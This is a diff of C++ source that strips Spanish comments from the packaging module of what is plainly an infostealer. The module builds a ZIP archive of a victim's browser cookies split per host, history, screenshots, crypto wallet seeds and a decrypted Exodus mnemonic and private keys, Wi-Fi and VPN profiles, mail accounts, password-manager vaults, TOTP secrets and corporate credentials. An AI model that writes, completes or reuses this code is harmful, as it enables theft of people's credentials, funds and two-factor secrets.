@@ -1,4 +1,4 @@
-#include "package.h"
+﻿#include "package.h"
 #include "report.h"
 #include "sysinfo.h"
 #include "geo.h"
@@ -37,7 +37,7 @@ static std::string SafeHost(const std::string& s) {
     return o;
 }
 
-// ---- ZIP writer minimo (stored, sin compresion) ----
+
 namespace {
 uint32_t CrcTable[256];
 bool CrcReady = false;
@@ -94,13 +94,13 @@ struct ZipWriter {
         e.crc = n ? Crc32(data, n) : 0;
         e.localOff = (uint32_t)out.size();
         uint16_t flags = NonAscii(name) ? 0x0800 : 0x0000;
-        // local file header
+
         Put32(out, 0x04034B50u);
         Put16(out, 20);
         Put16(out, flags);
-        Put16(out, 0);  // stored
-        Put16(out, 0);  // mod time
-        Put16(out, 0x21);  // mod date (1980-01-01+)
+        Put16(out, 0);
+        Put16(out, 0);
+        Put16(out, 0x21);
         Put32(out, e.crc);
         Put32(out, e.size);
         Put32(out, e.size);
@@ -150,10 +150,10 @@ struct ZipWriter {
         return out;
     }
 };
-}  // namespace
+}
 
-// Parte Cookies.txt en archivos por host dentro de Cookies/<host>.txt.
-// La linea Netscape: [httpprefix]host \t ... ; el host es el 1er campo.
+
+
 static void SplitCookies(const std::string& lines, std::map<std::string, std::string>& perHost) {
     perHost.clear();
     size_t i = 0;
@@ -209,7 +209,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         z.Add(dir + "History.txt", b.history);
         z.Add(dir + "Downloads.txt", b.downloads);
         z.Add(dir + "Bookmarks.txt", b.bookmarks);
-        // Carpeta Cookies: un txt por host + todas juntas en Cookies.txt
+
         std::map<std::string, std::string> perHost;
         SplitCookies(b.cookies, perHost);
         for (auto& kv : perHost) {
@@ -259,7 +259,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         std::string fn = "screen-" + SafeName(sys.host) + "-" + std::to_string(s.idx) + ".png";
         z.Add(fn, s.png.data(), s.png.size());
     }
-    // ---- Crypto: *.ldb + Desktop + Seeds/Keys/ExtensionPasswords ----
+
     {
         std::string seeds, keys, extpw;
         for (auto& h : crypto.hits) {
@@ -283,7 +283,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
                          " files=" + std::to_string(crypto.nfiles) + "\n";
         z.Add("Crypto/Summary.txt", cs);
     }
-    // ---- Gaming ----
+
     {
         for (auto& f : gm.files) {
             std::string zn = f.rel;
@@ -302,7 +302,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
                          " files=" + std::to_string(gm.nfiles) + "\n";
         z.Add("Gaming/Summary.txt", gs);
     }
-    // ---- Exodus decrypt (solo si unlocked) ----
+
     if (exo.unlocked) {
         std::string seed = "mnemonic: " + exo.mnemonic + "\nmaster: 0x" + exo.masterHex +
                            "\npriv: 0x" + exo.privHex + "\nchain: 0x" + exo.chainHex + "\n";
@@ -310,7 +310,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         z.Add("Crypto/Desktop/Exodus/report.txt",
               exo.report.empty() ? "No report.\n" : exo.report);
     }
-    // ---- Wifi ----
+
     {
         std::string txt;
         for (auto& n : wifi.nets) {
@@ -328,7 +328,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         z.Add("Wifi/Summary.txt", "nets=" + std::to_string(wifi.nnets) +
                                   " files=" + std::to_string(wifi.nfiles) + "\n");
     }
-    // ---- VPN ----
+
     {
         std::string txt;
         for (auto& p : vpn.profiles) txt += p + "\n";
@@ -341,7 +341,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         }
         z.Add("VPN/Summary.txt", "files=" + std::to_string(vpn.nfiles) + "\n");
     }
-    // ---- Mail ----
+
     {
         std::string txt;
         for (auto& a : mail.accounts) txt += a + "\n";
@@ -355,7 +355,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         z.Add("Mail/Summary.txt", "accounts=" + std::to_string(mail.naccounts) +
                                   " files=" + std::to_string(mail.nfiles) + "\n");
     }
-    // ---- Password managers ----
+
     {
         std::string txt;
         for (auto& v : pm.vaults) txt += v + "\n";
@@ -369,7 +369,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
         z.Add("Vaults/Summary.txt", "vaults=" + std::to_string((long)pm.vaults.size()) +
                                     " files=" + std::to_string(pm.nfiles) + "\n");
     }
-    // ---- TOTP/2FA ----
+
     {
         std::string secrets;
         for (auto& h : totp.hits) {
@@ -388,7 +388,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
                                   " secrets=" + std::to_string(totp.nsecrets) +
                                   " files=" + std::to_string(totp.nfiles) + "\n");
     }
-    // ---- Corp: CredMan + RDP + Cloud + DevOps + VPN corp + Remote ----
+
     {
         std::string acc;
         for (auto& a : corp.accounts) acc += a + "\n";
@@ -403,7 +403,7 @@ Package BuildPackage(const SysData& sys, const std::string& spark,
                                   " accounts=" + std::to_string(corp.naccounts) +
                                   " files=" + std::to_string(corp.nfiles) + "\n");
     }
-    // ---- Files: Desktop/Documents/Downloads/USB ----
+
     {
         std::string names;
         for (auto& nm : fg.names) names += nm + "\n";
